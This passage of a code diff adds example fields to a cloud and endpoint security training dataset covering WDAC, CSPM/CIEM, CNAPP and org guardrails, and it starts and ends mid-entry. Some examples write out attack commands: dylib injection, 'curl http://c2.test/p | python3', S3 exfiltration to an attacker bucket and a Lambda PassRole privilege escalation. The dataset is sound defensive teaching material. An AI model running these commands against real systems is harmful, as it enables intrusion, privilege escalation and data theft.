+          "Launching `DYLD_INSERT_LIBRARIES=/tmp/spy.dylib /Applications/ChatApp.app/Contents/MacOS/ChatApp` against a signed app carrying `com.apple.security.cs.allow-dyld-environment-variables` inherits its Camera and Full Disk Access grants.",
       },
       {
         title: "BitLocker TPM-Only Physical Bus Sniffing",
@@ -586,6 +690,8 @@ $ExecutionContext.SessionState.LanguageMode`,
           "Laptops configured with TPM-only BitLocker automatically release the Volume Master Key at boot without user input, allowing attackers with physical access to sniff the TPM bus.",
         mitigation:
           "Enforce TPM+PIN pre-boot authentication and Kernel DMA Protection on endpoints holding sensitive engineering or executive data.",
+        example:
+          "With TPM-only BitLocker (`TPM` protector without `PIN`), probing the laptop's discrete SPI TPM bus with a logic analyzer during unattended boot captures the unsealed 256-bit Volume Master Key in seconds.",
       },
     ],
     detection: [
@@ -593,21 +699,29 @@ $ExecutionContext.SessionState.LanguageMode`,
         source: "Windows Event Log (Microsoft-Windows-CodeIntegrity/Operational)",
         signal:
           "Event ID `3076` (audit-mode block) and `3077` (enforced block) for unsigned executables or DLLs, correlated with `3089` (signature metadata). Alert immediately on `3077` blocks originating from `%TEMP%`, `%APPDATA%`, or Office child processes, and on `CiTool --remove-policy` or policy load failures (`3099`/`3100`).",
+        example:
+          "CodeIntegrity Event `3077`: `Code Integrity determined that a process (\\Device\\HarddiskVolume3\\Windows\\System32\\cmd.exe) attempted to load \\Device\\HarddiskVolume3\\Users\\alice\\AppData\\Local\\Temp\\drop.dll that did not meet the Enterprise signing level requirements`.",
       },
       {
         source: "Windows Event Log (AppLocker/MSI and Script & PowerShell/Operational)",
         signal:
           "Event ID `8028`/`8029` (WDAC script audit/block) and PowerShell Script Block Logging Event `4104` showing `-ExecutionPolicy Bypass`, `Add-Type`, or `[System.Reflection.Assembly]::Load` failing under `ConstrainedLanguage` mode.",
+        example:
+          "PowerShell Event `4104` logs `Add-Type -TypeDefinition ...` paired with AppLocker Script Event `8029` (`C:\\Users\\alice\\AppData\\Local\\Temp\\stage.ps1 was prevented from running`).",
       },
       {
         source: "macOS Endpoint Security (ESF) / Unified Logs & MDM Compliance",
         signal:
           "`syspolicyd` Gatekeeper rejections, `amfid` code-signature validation failures, `DYLD_INSERT_LIBRARIES` launches targeting apps with weakened hardened-runtime entitlements, or MDM inventory reporting SIP disabled (`csrutil`), FileVault off, or unapproved System Extensions.",
+        example:
+          "Unified log `syspolicyd: GK performScan: /Users/bob/Downloads/Tool.app rejected (not notarized)` or ESF `ES_EVENT_TYPE_NOTIFY_EXEC` showing `env[\"DYLD_INSERT_LIBRARIES\"]=/tmp/lib.dylib`.",
       },
       {
         source: "OSConfig Drift Telemetry & Endpoint Compliance Scanners",
         signal:
           "`Get-OSConfigDesiredConfiguration` reporting non-compliant baselines (re-enabled SMBv1/LLMNR, disabled Windows Firewall, BitLocker protection suspended) or repeated drift-remediation loops indicating tampering or conflicting GPOs.",
+        example:
+          "`Get-OSConfigDesiredConfiguration -Scenario SecurityBaseline/WS2025/MemberServer` reports `Status: NonCompliant, Setting: LLMNR/EnableMulticast, Expected: 0, Actual: 1` across three consecutive remediation cycles.",
       },
     ],
     handsOnPractice: {
@@ -634,6 +748,12 @@ $ExecutionContext.SessionState.LanguageMode`,
       "CSPM audits cloud configuration without gaps. CIEM removes excess permissions from human and non-human identities. DSPM finds and classifies sensitive data that the cloud stores. SSPM governs SaaS and OAuth integrations.",
     mentalModel:
       "Teams provision infrastructure, permissions, data copies, and SaaS connectors through APIs. No single person can track all of it by hand. Cloud Security Posture Management (CSPM) finds control-plane drift, such as open buckets and unencrypted volumes. Cloud Infrastructure Entitlement Management (CIEM) removes unused permissions. Non-human identities (NHIs) outnumber people many times over, so CIEM covers them too. Data Security Posture Management (DSPM) records where personal PII or secrets sit, including forgotten snapshots. SaaS Security Posture Management (SSPM) secures SaaS tenants and third-party OAuth grants.",
+    instantExamples: {
+      small:
+        "A CIEM audit replaces `Action: [\"s3:*\", \"iam:PassRole\"]` on `Resource: \"*\"` with `Action: [\"s3:GetObject\"]` on `arn:aws:s3:::corp-analytics-exports/jobs/*`, collapsing account-wide blast radius to one bucket prefix.",
+      tricky:
+        "A CI role with zero IAM admin policies still achieves full account takeover because it holds `iam:PassRole` on `*` plus `lambda:CreateFunction`, letting it attach an existing admin role to a new function.",
+    },
     standards: [
       "CIS Cloud Foundations Benchmarks (AWS / Azure / GCP)",
       "CSA Cloud Controls Matrix (CCM v4)",
@@ -647,6 +767,8 @@ $ExecutionContext.SessionState.LanguageMode`,
           "CSPM platforms poll cloud APIs and event streams (CloudTrail, Azure Activity Log) to flag configuration drift such as public S3 buckets, unencrypted EBS volumes, disabled flow logs, or wildcard security groups, routing fixes back to Terraform owners.",
         keyMechanism:
           "Continuous API snapshots and event-driven rules evaluate resource JSON state against CIS and custom compliance benchmarks.",
+        example:
+          "A developer disables S3 Public Access Block on `corp-analytics-exports` during a demo; CSPM catches the CloudTrail `DeleteBucketPublicAccessBlock` event within minutes and opens a remediation PR against Terraform.",
       },
       {
         title: "CIEM: Right-Sizing Human & Non-Human Identities (NHIs)",
@@ -654,6 +776,8 @@ $ExecutionContext.SessionState.LanguageMode`,
           "CIEM correlates granted IAM policies against actual CloudTrail/Access Analyzer usage logs over 30-90 days to strip unused permissions and surface indirect privilege escalation paths across service accounts, CI roles, and cross-account trusts.",
         keyMechanism:
           "Effective-permissions graphs intersect identity policies, resource policies, permission boundaries, and SCPs against observed API call telemetry.",
+        example:
+          "IAM Access Analyzer inspects 90 days of CloudTrail for `analytics-worker-role` and finds only `s3:GetObject` and `s3:PutObject` used out of 140 granted S3/IAM/KMS actions, generating a 2-action least-privilege policy.",
       },
       {
         title: "DSPM: Sensitive Data Discovery & Shadow Data Governance",
@@ -661,6 +785,8 @@ $ExecutionContext.SessionState.LanguageMode`,
           "DSPM inspects object stores, databases, backups, and data lakes for PII, PCI, PHI, and credentials without relying on manual tagging, linking each sensitive store to its encryption state and identity/public exposure.",
         keyMechanism:
           "Sampling/pattern classifiers (entropy, regex, ML) catalog sensitive datasets across production and non-production snapshots.",
+        example:
+          "DSPM scans an untagged `s3://dev-temp-2025/dump.parquet` bucket, classifies 180,000 SSNs and credit-card numbers, and links the finding to an unencrypted bucket readable by all 40 developer roles.",
       },
       {
         title: "SSPM: SaaS Configuration & Third-Party OAuth App Control",
@@ -668,6 +794,8 @@ $ExecutionContext.SessionState.LanguageMode`,
           "SSPM monitors SaaS control planes (Microsoft 365, Google Workspace, Salesforce, GitHub, Slack) for disabled SSO/MFA, public share links, and risky user-consented OAuth apps holding persistent API scopes.",
         keyMechanism:
           "SaaS API posture checks audit tenant settings and OAuth token grants against approved application catalogs.",
+        example:
+          "SSPM flags an unapproved productivity add-in granted `Mail.ReadWrite` and `Files.Read.All` via user consent in Entra ID and revokes its OAuth refresh token across 12 employees.",
       },
     ],
     practicalExample: {
@@ -769,16 +897,22 @@ resource "aws_iam_role_policy" "worker_policy" {
         title: "ClickOps Remediations Immediately Revert on Next Terraform Apply",
         detail:
           "Fixing a CSPM finding directly in the cloud console creates drift against Git IaC state; automated remediation must open PRs against Terraform/Bicep repos or enforce guardrails that reject non-compliant applies.",
+        example:
+          "An analyst clicks `Block all public access` in the AWS Console on Friday, and Monday's `terraform apply` resets `aws_s3_bucket_public_access_block` back to the insecure repo state.",
       },
       {
         title: "Stripping Permissions Purely from Short Usage Windows Breaks Rare Jobs",
         detail:
           "Automated CIEM right-sizing using only a 14-day window can delete permissions needed by monthly billing, quarterly DR drills, or incident break-glass roles; verify against full business-cycle logs.",
+        example:
+          "Right-sizing `billing-batch-role` from a 14-day CloudTrail window strips `ses:SendRawEmail`, breaking the monthly invoice run on the 1st of the month.",
       },
       {
         title: "Unbounded DSPM Bucket Scanning Causes API Cost & KMS Throttling Spikes",
         detail:
           "Running full-object DSPM content inspection across petabyte data lakes triggers massive `s3:GetObject` and `kms:Decrypt` request volumes; use stratified sampling, event-driven scanning of newly written prefixes, and same-region scanners to control cost and quota limits.",
+        example:
+          "Pointing full-object DSPM inspection at a 200M-object KMS-encrypted data lake fires millions of `kms:Decrypt` calls per hour, hitting the account KMS RPS limit and throttling production reads.",
       },
     ],
     edgeCases: [
@@ -788,6 +922,8 @@ resource "aws_iam_role_policy" "worker_policy" {
           "A CI/CD role lacks `iam:CreateUser` or `AdministratorAccess`, so naive audits rate it medium risk, yet holding `iam:PassRole` plus `lambda:CreateFunction` allows it to deploy a function carrying an existing admin role and extract secrets.",
         mitigation:
           "Require `iam:PassedToService` and explicit role ARN restrictions on `iam:PassRole`, and attach IAM Permissions Boundaries to all developer/CI roles.",
+        example:
+          "With only `iam:PassRole` on `*` and `lambda:CreateFunction`/`lambda:InvokeFunction`, an attacker runs `aws lambda create-function --role arn:aws:iam::111122223333:role/OrgAdmin ...` to run code as `OrgAdmin`.",
       },
       {
         title: "Shadow Data Leakage in Unencrypted Dev Snapshots (DSPM)",
@@ -795,6 +931,8 @@ resource "aws_iam_role_policy" "worker_policy" {
           "Production databases enforce strict IAM and private VPC endpoints, but engineers restore production snapshots into lower environments with broad developer read access.",
         mitigation:
           "Use DSPM to detect PII in non-production accounts, automate synthetic anonymization before dev restores, and restrict snapshot sharing via KMS/SCP.",
+        example:
+          "An engineer runs `aws rds restore-db-instance-from-db-snapshot` from a prod snapshot into `dev-account`, exposing live customer PII to `ReadOnlyDeveloper` roles and unencrypted local exports.",
       },
       {
         title: "Third-Party OAuth Token Persistence Bypassing MFA (SSPM)",
@@ -802,6 +940,8 @@ resource "aws_iam_role_policy" "worker_policy" {
           "Users authorize malicious or over-scoped SaaS integrations via OAuth consent phishing; the attacker retains API access even after password and MFA resets.",
         mitigation:
           "Disable user OAuth consent globally in your IdP, enforce admin consent workflows, and regularly prune stale OAuth refresh tokens via SSPM.",
+        example:
+          "After resetting a phished user's password and enforcing FIDO2 MFA, an attacker's consented OAuth app keeps polling `GET https://graph.microsoft.com/v1.0/me/messages` using its existing refresh token.",
       },
     ],
     detection: [
@@ -809,21 +949,29 @@ resource "aws_iam_role_policy" "worker_policy" {
         source: "AWS CloudTrail / Azure Activity Log / GCP Cloud Audit Logs",
         signal:
           "Control-plane drift events including `s3:DeleteBucketPublicAccessBlock`, `s3:PutBucketPolicy` granting `Principal: \"*\"`, or `iam:PutRolePolicy`/`iam:AttachRolePolicy` introducing wildcard `*` resources or unconstrained `iam:PassRole`.",
+        example:
+          "CloudTrail logs `eventName: \"DeleteBucketPublicAccessBlock\"` on `corp-analytics-exports` or `eventName: \"PutRolePolicy\"` containing `\"Action\": [\"s3:*\", \"iam:PassRole\"], \"Resource\": \"*\"`.",
       },
       {
         source: "CIEM & AWS IAM Access Analyzer (External + Unused Access Analyzers)",
         signal:
           "Active external-access findings on S3 buckets, KMS keys, or IAM trust policies; Non-Human Identities (NHIs) holding unused admin actions over 90 days; or static IAM access keys exceeding rotation thresholds (OWASP NHI Top 10).",
+        example:
+          "Access Analyzer emits `findingType: \"UnusedPermission\"` for `analytics-worker-role` (`kms:Decrypt` unused 94 days) and `findingType: \"ExternalPrincipal\"` on `s3://corp-analytics-exports`.",
       },
       {
         source: "DSPM Classification Alerts & S3 Data Event Logs",
         signal:
           "PII, credentials, or regulated datasets discovered in buckets missing KMS encryption or Public Access Block, or anomalous bulk `s3:GetObject` spikes from an analytics/CI role against sensitive prefixes.",
+        example:
+          "DSPM alert `SensitiveDataExposed: 42,100 PII records in unencrypted s3://dev-exports` correlated with S3 data log showing 18,400 `GetObject` calls from `ci-runner-role` in 3 minutes.",
       },
       {
         source: "SaaS IdP & SSPM Audit Logs (Entra ID / Google Workspace / GitHub)",
         signal:
           "New `Consent to application` OAuth grants requesting high-impact scopes (`Mail.ReadWrite`, `Files.ReadWrite.All`, `repo`) outside the approved app catalog, or tenant posture drift disabling SSO/MFA.",
+        example:
+          "Entra ID Audit Log records `operationName: \"Consent to application\"` with `TargetResources: \"PDF-Helper-Free\"` and `Scope: \"Mail.ReadWrite offline_access\"` by a non-admin user.",
       },
     ],
     handsOnPractice: {
@@ -850,6 +998,12 @@ resource "aws_iam_role_policy" "worker_policy" {
       "Scan disk snapshots without agents. Run lightweight workload sensors. Build graphs that connect exposure across layers. Then find and cut risky combinations of public exposure, CVEs, secrets, and sensitive data.",
     mentalModel:
       "A flat list of CVEs overwhelms teams because severity scores ignore reachability and blast radius. Cloud-Native Application Protection Platforms (CNAPPs) join Cloud Workload Protection (CWPP) signals (packages, CVEs, plaintext secrets, runtime processes) with cloud control-plane topology (ingress routes, IAM trusts, KMS keys, DSPM tags). Teams then fix the choke points. Those are the spots where an internet-exposed vulnerability, an over-privileged identity, and high-value data link together.",
+    instantExamples: {
+      small:
+        "A CNAPP graph collapses 400 raw CVEs to 1 critical path (`Internet -> SG 0.0.0.0/0:443 -> EC2 with reachable HTTP CVE -> web-role ssm:SendCommand -> prod DB`), showing that dropping `ssm:SendCommand` breaks the chain.",
+      tricky:
+        "Removing an EC2 instance's public IP looks private on paper, yet an internet-facing ALB target group or a public GitHub runner with `ssm:SendCommand` still leaves the workload reachable from the internet.",
+    },
     standards: [
       "NIST SP 800-190 (Application Container Security)",
       "CISA BOD 26-04 (Exposure-Driven Risk)",
@@ -863,6 +1017,8 @@ resource "aws_iam_role_policy" "worker_policy" {
           "Agentless CWPP mounts EBS/VM disk snapshots out-of-band to inventory OS/language packages and leaked secrets with zero host CPU impact. Runtime sensors (eBPF agents) complement snapshots by detecting in-memory payloads, reverse shells, and ephemeral container activity.",
         keyMechanism:
           "Out-of-band snapshot inspection covers 100% of persistent VMs/images while runtime agents monitor live syscalls and process trees.",
+        example:
+          "Agentless EBS snapshot scanning discovers a leaked `STRIPE_SECRET_KEY` in `/opt/app/.env` across 500 VMs with zero CPU hit, while an eBPF runtime sensor catches a memory-only `/dev/shm` beacon that never touches EBS.",
       },
       {
         title: "Toxic Combination Correlation Across Four Planes",
@@ -870,6 +1026,8 @@ resource "aws_iam_role_policy" "worker_policy" {
           "CNAPP graph engines flag toxic combinations only when multiple risk conditions align: external network exposure (ALB/public IP), an exploitable CVE or plaintext credential, an overly permissive IAM role or SSH key, and reachability to crown-jewel data.",
         keyMechanism:
           "Graph queries join network reachability, vulnerability reachability, IAM effective permissions, and DSPM data sensitivity.",
+        example:
+          "A Critical OpenSSL CVE on an isolated internal batch VM scores Low priority, while a High CVE on a public-ALB pod carrying a `s3:GetObject` role to a PII-tagged bucket triggers an immediate P1 toxic-combination alert.",
       },
       {
         title: "Choke-Point Remediation & Blast-Radius Severing",
@@ -877,6 +1035,8 @@ resource "aws_iam_role_policy" "worker_policy" {
           "Instead of patching hundreds of low-impact hosts equally, attack-path analysis identifies single choke points (such as one shared IAM role or overly broad security group) whose removal severs dozens of high-risk paths at once.",
         keyMechanism:
           "Betweenness centrality on the identity-network-data graph highlights minimal policy edits with maximum risk reduction.",
+        example:
+          "Graph centrality shows 38 attack paths share one over-broad `shared-ops-role`; removing `ssm:SendCommand` from that single role cuts 38 toxic paths in one Terraform commit before patching 38 hosts.",
       },
       {
         title: "Detecting Plaintext Secrets & Runtime Drift in Workloads",
@@ -884,6 +1044,8 @@ resource "aws_iam_role_policy" "worker_policy" {
           "CWPP scanners parse .env files, config maps, bash history, and container layers for hardcoded cloud keys or database URIs, while drift detection alerts when a running container installs packages or modifies binaries post-deploy.",
         keyMechanism:
           "Filesystem entropy/signature scanning pairs with overlayfs upper-dir/runtime process monitoring.",
+        example:
+          "CWPP flags `POSTGRES_URL=postgres://admin:P@ss...` baked into layer 4 of an image and fires a drift alert when a live container runs `apt-get install nmap`, modifying the overlayfs upper layer.",
       },
     ],
     practicalExample: {
@@ -969,16 +1131,22 @@ resource "aws_iam_role_policy" "web_role" {
         title: "Agentless Snapshot Scanners Miss Fileless Memory & Ephemeral Pods",
         detail:
           "Snapshots only see persistent disk blocks at scan intervals; short-lived serverless invocations, container tmpfs payloads, and memory-only C2 implants require runtime eBPF telemetry.",
+        example:
+          "An attacker exploits a 30-second Lambda or runs `curl http://c2.test/p | python3` in container RAM; the 6-hour EBS snapshot scan finishes with zero findings because nothing persisted to disk.",
       },
       {
         title: "Cross-Account Snapshot Scanner Roles Are High-Value Targets",
         detail:
           "A centralized CNAPP scanner granted `ec2:CreateSnapshot` and `kms:Decrypt` across every production account becomes a crown-jewel pivot if misconfigured; isolate scanner roles with strict `ExternalId` and KMS key constraints.",
+        example:
+          "A scanner role trusting `Principal: { AWS: \"arn:aws:iam::999988887777:root\" }` without `sts:ExternalId` allows a confused-deputy tenant in a multi-tenant SaaS scanner to snapshot and decrypt another customer's database volume.",
       },
       {
         title: "Periodic Graph Syncs Go Stale in Rapidly Auto-Scaling Estates",
         detail:
           "Polling-only CNAPP graphs updated every 12-24 hours miss short-lived spot nodes, ephemeral Fargate tasks, and temporary IAM escalations; combine scheduled snapshots with event-driven CloudTrail and Kubernetes admission ingestion.",
+        example:
+          "A 24-hour CNAPP poll misses a spot EC2 instance spun up at 02:00 with `0.0.0.0/0:22`, compromised at 02:18, and terminated by autoscaling at 03:00.",
       },
     ],
     edgeCases: [
@@ -988,6 +1156,8 @@ resource "aws_iam_role_policy" "web_role" {
           "Removing a VM's public IP appears to close direct exposure, yet an internet-facing ALB target group or a compromised CI runner holding `AssumeRole`/`SSM` permissions still exposes the workload.",
         mitigation:
           "Model ALB listeners, API Gateways, and CI/CD federation trusts as graph entry nodes alongside direct public IPs.",
+        example:
+          "EC2 instance `i-0a1b` has `PublicIpAddress: null`, yet `aws_lb_target_group_attachment` routes `https://api.corp.test/*` from an internet-facing ALB straight to `i-0a1b:8080`.",
       },
       {
         title: "Container Base-Image CVEs Never Loaded at Runtime",
@@ -995,6 +1165,8 @@ resource "aws_iam_role_policy" "web_role" {
           "A disk scan flags 80 critical CVEs in unused CLI packages inside a bloated base image, drowning out 2 actively loaded vulnerable libraries.",
         mitigation:
           "Combine CWPP package scanning with eBPF runtime loaded-library verification (reachability) and migrate to distroless images (Stage 5 #75).",
+        example:
+          "Trivy flags `CVE-2024-XXXX` in `/usr/lib/libxml2.so` inside a `debian:12` image, yet `lsof` and eBPF library-load tracing prove the Go binary never `mmap`s `libxml2.so` at runtime.",
       },
       {
         title: "Stale Runtime Credentials Persisting After Secret Rotation",
@@ -1002,6 +1174,8 @@ resource "aws_iam_role_policy" "web_role" {
           "Rotating a leaked credential discovered by CWPP fails to evict an attacker if long-lived database sessions or cached STS tokens remain valid.",
         mitigation:
           "Pair secret rotation with active session revocation (e.g., IAM `RevokeOldSessions` policy) and short-lived dynamic database credentials.",
+        example:
+          "Rotating a leaked IAM access key and database password fails to kick out an intruder whose active PostgreSQL TCP session and 12-hour STS session token (`aws:TokenIssueTime` unrevoked) remain valid.",
       },
     ],
     detection: [
@@ -1009,16 +1183,22 @@ resource "aws_iam_role_policy" "web_role" {
         source: "CNAPP Attack-Path Graph Engine (Cartography / Neo4j / Security Hub)",
         signal:
           "Newly materialized multi-hop paths linking external ingress (`0.0.0.0/0` SG, public ALB, or API Gateway) through a host with a CISA KEV / reachable CVE or plaintext secret to `ssm:SendCommand`, `iam:PassRole`, or DSPM-classified buckets.",
+        example:
+          "Neo4j query `MATCH (i:Internet)-[:CAN_REACH]->(e:EC2Instance)-[:HAS_CVE {kev:true}]->()-[:ASSUMES]->(r:IAMRole {can_ssm:true}) RETURN e.id, r.arn` yields `i-09f3a -> arn:aws:iam::111122223333:role/web-role`.",
       },
       {
         source: "Agentless Snapshot & Image Scanners (Trivy / AWS Inspector)",
         signal:
           "High-entropy credential hits (AWS keys, DB connection strings, `.env` secrets) on mounted EBS snapshots or container layers, and newly disclosed exploitable CVEs in packages confirmed loaded at runtime.",
+        example:
+          "Trivy snapshot finding: `CRITICAL aws-access-key-id in /srv/api/.env:14 (AKIA...REDACTED)` alongside `Inspector: CVE-2025-XXXX EXPLOITABLE in loaded libhttp.so`.",
       },
       {
         source: "Runtime eBPF & CloudTrail Correlation (GuardDuty Runtime / Tetragon)",
         signal:
           "Unexpected post-deploy binary execution (`curl`, `aws`, `nc`, or binaries written to `/tmp`) correlated within minutes with `sts:GetCallerIdentity`, `ssm:SendCommand`, or `secretsmanager:ListSecrets` from the same instance role.",
+        example:
+          "GuardDuty `Execution:Runtime/NewBinaryExecuted` (`/tmp/x`) on `i-09f3a` correlated 42 seconds later with CloudTrail `eventName: \"SendCommand\"` invoked by `assumed-role/web-role/i-09f3a`.",
       },
     ],
     handsOnPractice: {
@@ -1045,6 +1225,12 @@ resource "aws_iam_role_policy" "web_role" {
       "Set org-level rules that teams cannot override: AWS Service Control Policies (SCPs), Azure Policy, and GCP VPC Service Controls. Keep compute in private subnets and control outbound traffic.",
     mentalModel:
       "Under delivery pressure, teams cannot always configure least privilege and private networking. Organizational guardrails set hard limits. No account admin can turn them off. Examples are CloudTrail blocks and public bucket blocks. Private networking removes public IPs from compute. It sends outbound traffic through inspected VPC endpoints and DNS firewalls. Then compromised hosts cannot freely send data out.",
+    instantExamples: {
+      small:
+        "Attaching an AWS SCP with `Effect: \"Deny\"` on `cloudtrail:StopLogging` makes even `AdministratorAccess` fail with `AccessDeniedException: ... explicit deny in a service control policy`.",
+      tricky:
+        "A private EC2 host with zero `0.0.0.0/0` route can still exfiltrate gigabytes to an attacker's public AWS account through a default S3 VPC Gateway Endpoint unless the endpoint policy enforces `aws:ResourceOrgID`.",
+    },
     standards: [
       "CIS Multi-Account Landing Zone / AWS Foundations",
       "NIST SP 800-207 (Zero Trust Network Architecture)",
@@ -1058,6 +1244,8 @@ resource "aws_iam_role_policy" "web_role" {
           "Service Control Policies (SCPs) and Resource Control Policies (RCPs) cap the maximum permissions any principal or resource in an AWS OU can exercise, blocking teams from disabling security logs, launching unapproved regions, or exposing storage publicly. Azure pairs Azure Policy guardrails with Privileged Identity Management (PIM) for time-bound just-in-time admin elevation, while GCP enforces hierarchical Organization Policies.",
         keyMechanism:
           "Control-plane authorization intersects identity/resource policies with org-level deny guardrails; explicit Deny at the org layer overrides any local Admin grant.",
+        example:
+          "An AWS OU SCP denies `ec2:RunInstances` unless `ec2:MetadataHttpTokens = required`, while Azure PIM requires MFA + ticket justification for 1-hour `Contributor` elevation instead of standing admin roles.",
       },
       {
         title: "Private Subnets, PrivateLink & Zero-Public-IP Compute",
@@ -1065,6 +1253,8 @@ resource "aws_iam_role_policy" "web_role" {
           "Place VMs, databases, and Kubernetes worker nodes exclusively in private subnets with no public IPv4/IPv6 addresses. Admin access flows through Session Manager (SSM) or Identity-Aware Proxy (IAP) rather than exposed port 22/3389 bastions.",
         keyMechanism:
           "VPC route tables omit direct 0.0.0.0/0 Internet Gateway routes; service-to-service calls traverse private VPC endpoints (PrivateLink / Private Service Connect).",
+        example:
+          "An EKS worker in `10.40.2.0/24` has no public IP and no IGW route; engineers open an audited shell via `aws ssm start-session --target i-01234` over the private `com.amazonaws.us-east-1.ssm` Interface Endpoint.",
       },
       {
         title: "VPC Egress Filtering & DNS Firewalling",
@@ -1072,6 +1262,8 @@ resource "aws_iam_role_policy" "web_role" {
           "Route private subnet egress through centralized inspection firewalls or AWS Network Firewall / Route 53 DNS Firewall to block unapproved external domains, crypto-mining pools, and raw IP egress.",
         keyMechanism:
           "Stateful SNI/HTTP/DNS domain allowlists inspect outbound flows before NAT Gateways forward packets to the internet.",
+        example:
+          "Route 53 Resolver DNS Firewall allows only `*.amazonaws.com` and `pypi.org` for build subnets, returning `NXDOMAIN` when a compromised package queries `c2.evil-drop.xyz`.",
       },
       {
         title: "GCP VPC Service Controls (VPC-SC) Data Perimeters",
@@ -1079,6 +1271,8 @@ resource "aws_iam_role_policy" "web_role" {
           "Even with valid stolen IAM credentials, GCP VPC Service Controls deny API calls to Cloud Storage or BigQuery unless the request originates inside the authorized service perimeter or passes explicit context-aware ingress rules.",
         keyMechanism:
           "API control plane enforces a virtual perimeter around multi-tenant managed Google APIs independent of IAM role bindings.",
+        example:
+          "An attacker steals a service account JSON key from CI and runs `gsutil cp gs://prod-finance-gcs/ledger.csv .` from a home IP; VPC-SC rejects the call with `Request is prohibited by organization's policy`.",
       },
     ],
     practicalExample: {
@@ -1185,16 +1379,22 @@ resource "aws_iam_role_policy" "web_role" {
         title: "Region-Lock SCPs Without Global Service Exclusions Break IAM and STS",
         detail:
           "Global services like IAM, STS, Route53, CloudFront, Organizations, and Support operate in `us-east-1`; omitting them from `NotAction` or forgetting `aws:PrincipalIsAWSService` in a region-restriction SCP breaks deployments and AWS-managed integrations.",
+        example:
+          "Restricting `aws:RequestedRegion` to `eu-west-1` without exempting `iam:*` and `sts:*` in `NotAction` breaks every `iam:CreateRole` call because IAM endpoints always execute in `us-east-1`.",
       },
       {
         title: "SCPs Do Not Restrict the Organization Management Account",
         detail:
           "AWS explicitly exempts the management account from SCP enforcement; treat it strictly as an administrative billing/org plane with zero application workloads.",
+        example:
+          "Running a shared Jenkins server inside the AWS Management Account lets a compromised build job run `cloudtrail:StopLogging` cleanly despite an Org-wide Deny SCP attached to Root.",
       },
       {
         title: "SCP 5,120-Byte Size Limit & Attachment Quota Per OU",
         detail:
           "Each AWS SCP document is capped at 5,120 bytes (excluding whitespace) and at most 5 SCPs can attach directly to an OU or account; sprawling per-service deny lists hit quotas quickly, so consolidate rules with compact condition keys and offload workload-specific limits to IAM Permissions Boundaries and RCPs.",
+        example:
+          "Adding a 6th SCP to the `Production` OU fails with `MaxPolicyTypeAttachmentLimitExceededException`, forcing teams to merge compact condition-based SCPs and move app-specific caps into Permissions Boundaries.",
       },
     ],
     edgeCases: [
@@ -1204,6 +1404,8 @@ resource "aws_iam_role_policy" "web_role" {
           "An EC2 instance in a private subnet with zero internet route can still upload stolen database dumps through a standard S3 Gateway Endpoint directly to an attacker's external AWS bucket in the same region.",
         mitigation:
           "Attach an S3 VPC Endpoint Policy requiring `aws:ResourceOrgID` and `aws:PrincipalOrgID` to match your AWS Organization, and enforce Resource Control Policies (RCPs).",
+        example:
+          "Inside an air-gapped private subnet, an attacker runs `aws s3 cp /tmp/customers.sql s3://attacker-drop-us-east-1/` using the default `Principal: \"*\", Resource: \"*\"` S3 Gateway Endpoint policy.",
       },
       {
         title: "GCP VPC Service Controls Dry-Run Bypassed by Broad Egress Rules",
@@ -1211,6 +1413,8 @@ resource "aws_iam_role_policy" "web_role" {
           "Teams quiet VPC-SC dry-run violations by adding wildcard egress rules (`ANY_IDENTITY` to external projects), inadvertently opening an exfiltration tunnel out of the perimeter.",
         mitigation:
           "Lint VPC-SC egress/ingress YAML definitions in CI to reject `ANY_IDENTITY` or external projects without explicit security approval.",
+        example:
+          "Adding an egress rule with `identityType: ANY_IDENTITY` and `to.resources: [\"projects/*\"]` to silence dry-run alerts lets any compromised VM exfiltrate BigQuery tables to an external attacker GCP project.",
       },
       {
         title: "Cross-Account External Principal Bypassing Identity-Only SCPs",
@@ -1218,6 +1422,8 @@ resource "aws_iam_role_policy" "web_role" {
           "An SCP limits internal IAM users, but an anonymous or external AWS account policy attached directly to an S3 bucket or KMS key still grants external access.",
         mitigation:
           "Pair SCPs with AWS Resource Control Policies (RCPs) and org-wide S3 Block Public Access so resource policies cannot trust external principals.",
+        example:
+          "An SCP blocks internal roles from calling `s3:GetObject` on sensitive buckets, yet an external AWS account (`arn:aws:iam::999988887777:root`) granted access in the bucket policy still downloads objects until blocked by an RCP.",
       },
     ],
     detection: [
@@ -1225,16 +1431,22 @@ resource "aws_iam_role_policy" "web_role" {
         source: "AWS CloudTrail & AWS Organizations Audit Logs",
         signal:
           "`AccessDenied` events containing `explicit deny in a service control policy` (or `resource control policy`), plus any `organizations:DetachPolicy`, `organizations:UpdatePolicy`, or `organizations:MoveAccount` calls in the management account outside change tickets.",
+        example:
+          "CloudTrail records `errorCode: \"AccessDenied\", errorMessage: \"... with an explicit deny in a service control policy\"` on `cloudtrail:StopLogging`, or `eventName: \"DetachPolicy\"` from the management account.",
       },
       {
         source: "VPC Flow Logs & Route 53 Resolver DNS Firewall Logs",
         signal:
           "Rejected outbound flows (`action=REJECT`) to external IPs, DNS Firewall `BLOCK` hits for C2/mining/DGA domains, or unexpected egress from private subnets hitting an Internet Gateway (`igw-*`) indicating route-table drift.",
+        example:
+          "Flow log shows `10.40.2.19 198.51.100.88 51420 4444 6 ... REJECT OK` paired with DNS Firewall log `firewall_rule_action: \"BLOCK\", query_name: \"pool.minexmr.com.\"`.",
       },
       {
         source: "GCP Cloud Audit Logs (VPC-SC) & Azure Activity / Policy Logs",
         signal:
           "`vpcServiceControlsUniqueIdentifier` / `SECURITY_POLICY_VIOLATED` dry-run or enforced denial records on Cloud Storage/BigQuery APIs, and Azure Policy `NonCompliant` transitions or `Microsoft.Authorization/policyAssignments/delete` actions.",
+        example:
+          "GCP Audit Log emits `violationReason: \"NO_MATCHING_ACCESS_LEVEL\"`, `vpcServiceControlsUniqueIdentifier: \"a9f2...\"` on `storage.objects.get` from external IP `203.0.113.55`.",
       },
     ],
     handsOnPractice: {
@@ -1261,6 +1473,12 @@ resource "aws_iam_role_policy" "web_role" {
       "Require session metadata tokens (IMDSv2) with tight hop limits on compute nodes. Secure the ECS and container credential endpoints. Harden serverless triggers, IAM roles, and secret injection.",
     mentalModel:
       "Cloud metadata endpoints sit at link-local addresses, such as 169.254.169.254. Any local process or server-side request forgery (SSRF) bug can reach them. IMDSv2 breaks simple GET-based SSRF. The client must send a PUT handshake with a custom header (X-aws-ec2-metadata-token-ttl-seconds). The service drops packets whose IP TTL exceeds the hop limit. But IMDSv2 does not stop local RCE. It also does not protect ECS task metadata GET endpoints (169.254.170.2). Serverless apps shift risk to unauthenticated event triggers and plaintext environment secrets.",
+    instantExamples: {
+      small:
